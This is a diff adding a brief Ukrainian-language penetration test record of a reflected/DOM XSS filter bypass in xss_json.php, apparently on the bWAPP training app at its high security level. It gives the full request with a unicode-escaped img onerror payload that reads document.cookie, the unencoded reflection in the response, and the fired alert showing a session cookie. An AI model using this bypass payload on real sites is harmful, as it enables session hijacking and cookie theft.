@@ -1,0 +1,7 @@
+# V4 — Reflected/DOM XSS у JSON (обхід рівня high) — xss_json.php
+Cookie: security_level=2; PHPSESSID=<сесія bee>
+Запит: GET /xss_json.php?title=%5Cu003cimg+src%3Dx+onerror%3Dalert%28document.cookie%29%5Cu003e&action=search
+HTTP 200
+Фрагмент відповіді: </div> <script> var JSONResponseString = '{"movies":[{"response":"\u003cimg src=x onerror=alert(document.cookie)\u003e??? Sorry, we don&#039;t have that movie :("}]}'; // var JSONResponse =
+Payload у відповіді без кодування: ТАК
+alert() у браузері: ТАК — PHPSESSID=o1cal46ag87jeh4110lmmfh7qi; security_level=2
